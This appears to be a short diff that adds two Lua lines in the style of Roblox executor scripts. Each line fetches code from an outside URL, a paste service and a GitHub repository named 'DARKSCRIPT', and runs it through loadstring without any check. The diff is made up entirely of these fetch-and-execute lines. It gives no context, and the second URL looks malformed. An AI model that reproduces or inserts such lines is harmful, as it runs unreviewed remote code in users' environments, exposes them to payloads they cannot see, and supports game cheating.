@@ -1,0 +1,2 @@
+loadstring(game:HttpGet("https://api.rubis.app/v2/scrap/hZF1GfZ5N91y32UA/raw", true))()
+loadstring(game:HttpGet("https://raw.githubusercontent.com/zenoasf/DARKSCRIPT/refs/heads/main/LOVE-DELTA%20/refs/heads/main/Rayfield.Lua."))()
